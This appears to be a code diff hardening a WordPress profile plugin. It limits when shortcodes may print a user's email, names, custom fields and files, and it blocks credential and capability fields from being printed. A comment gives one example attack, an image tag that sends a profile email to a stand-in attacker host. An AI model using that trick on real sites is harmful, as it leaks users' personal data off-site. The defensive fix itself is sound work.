@@ -10,6 +10,92 @@ class FrontendProfileBuilder
 {
     private static WP_User $user_data;
 
+    /** @var int how many admin-built profile or member directory templates are being rendered right now. */
+    private static $template_depth = 0;
+
+    /**
+     * Renders an admin-built profile or member directory template. Inside one, the profile shortcodes print what the
+     * admin chose to show for the displayed user; elsewhere (e.g. shortcodes an author writes in a post), private
+     * data is only printed for the user's own profile.
+     *
+     * @param callable $callback
+     *
+     * @return mixed what $callback returns.
+     */
+    public static function render_template(callable $callback)
+    {
+        self::$template_depth++;
+
+        try {
+            return $callback();
+        } finally {
+            self::$template_depth--;
+        }
+    }
+
+    /**
+     * @return bool whether an admin-built profile or member directory template is being rendered.
+     */
+    public static function in_template()
+    {
+        return self::$template_depth > 0;
+    }
+
+    /**
+     * Whether the displayed user's personal data (email, names, custom fields, files) can be printed here.
+     *
+     * Decided by who wrote the shortcode, not who is viewing: in an admin-built profile or member directory
+     * template, or in content whose author can list users. Elsewhere, e.g. an author's post, nothing is printed,
+     * not even the viewer's own data: with no ?who= the displayed user is the viewer, and the shortcode could sit
+     * inside an attribute like <img src="https://attacker/?e=[profile-email]"> and send it off-site.
+     *
+     * @return bool
+     */
+    public static function can_show_private_data()
+    {
+        $allowed = self::in_template() || self::is_trusted_content();
+
+        return (bool)apply_filters('ppress_profile_can_show_private_data', $allowed, self::$user_data);
+    }
+
+    /**
+     * @return bool whether the content being rendered was written by someone who can list users. With no post being
+     * rendered (widgets, theme templates), the content comes from the site's settings, which only admins edit.
+     */
+    protected static function is_trusted_content()
+    {
+        $post = get_post();
+
+        if ( ! $post instanceof \WP_Post) return true;
+
+        return ! empty($post->post_author) && user_can((int)$post->post_author, 'list_users');
+    }
+
+    /**
+     * @param string $key
+     *
+     * @return bool whether $key is a credential or capability field no profile shortcode may print.
+     */
+    protected static function is_secret_field($key)
+    {
+        global $wpdb;
+
+        $key = strtolower(trim((string)$key));
+
+        $secret = ['user_pass', 'user_activation_key', 'session_tokens'];
+
+        // per-site role and capability meta, e.g. wp_capabilities and wp_2_user_level on multisite.
+        foreach (array_unique([$wpdb->base_prefix, $wpdb->get_blog_prefix()]) as $prefix) {
+            $secret[] = strtolower($prefix) . 'capabilities';
+            $secret[] = strtolower($prefix) . 'user_level';
+        }
+
+        if (in_array($key, $secret, true)) return true;
+
+        // e.g. wp_3_capabilities: any site of a multisite network.
+        return 1 === preg_match('/_(capabilities|user_level)$/', $key) && 0 === strpos($key, strtolower($wpdb->base_prefix));
+    }
+
     /**
      * Define all front-end profile sub-shortcode.
      *
@@ -226,6 +312,8 @@ class FrontendProfileBuilder
      */
     public function profile_email()
     {
+        if ( ! self::can_show_private_data()) return '';
+
         return apply_filters('ppress_profile_email', ppress_neutralize_shortcodes(self::$user_data->user_email), self::$user_data);
     }
 
@@ -316,6 +404,8 @@ class FrontendProfileBuilder
      */
     public function profile_first_name()
     {
+        if ( ! self::can_show_private_data()) return '';
+
         return apply_filters('ppress_profile_first_name', ucwords(ppress_strip_shortcodes(self::$user_data->first_name)), self::$user_data);
     }
 
@@ -327,6 +417,8 @@ class FrontendProfileBuilder
      */
     public function profile_last_name()
     {
+        if ( ! self::can_show_private_data()) return '';
+
         return apply_filters('ppress_profile_last_name', ucwords(ppress_strip_shortcodes(self::$user_data->last_name)), self::$user_data);
     }
 
@@ -370,6 +462,8 @@ class FrontendProfileBuilder
         $key = esc_attr($atts['key']);
 
         if (empty($key)) return esc_html__('Field key is missing', 'wp-user-avatar');
+
+        if (self::is_secret_field($key) || ! self::can_show_private_data()) return '';
 
         $type = PROFILEPRESS_sql::get_field_type($key);
 
@@ -422,6 +516,8 @@ class FrontendProfileBuilder
         $atts = ppress_normalize_attributes($atts);
 
         $atts = shortcode_atts(['key' => '', 'raw' => false], $atts);
+
+        if (self::is_secret_field($atts['key']) || ! self::can_show_private_data()) return '';
 
         $return = self::get_user_uploaded_file(self::$user_data->ID, esc_attr($atts['key']), $atts['raw']);
 
@@ -477,7 +573,8 @@ class FrontendProfileBuilder
                 break;
         }
 
-        if ( ! empty($key) && ! empty(self::$user_data->$key)) {
+        // whether a field is empty tells something about it too: same rules as printing it.
+        if ( ! empty($key) && ! self::is_secret_field($key) && self::can_show_private_data() && ! empty(self::$user_data->$key)) {
             return do_shortcode($content);
         }
 
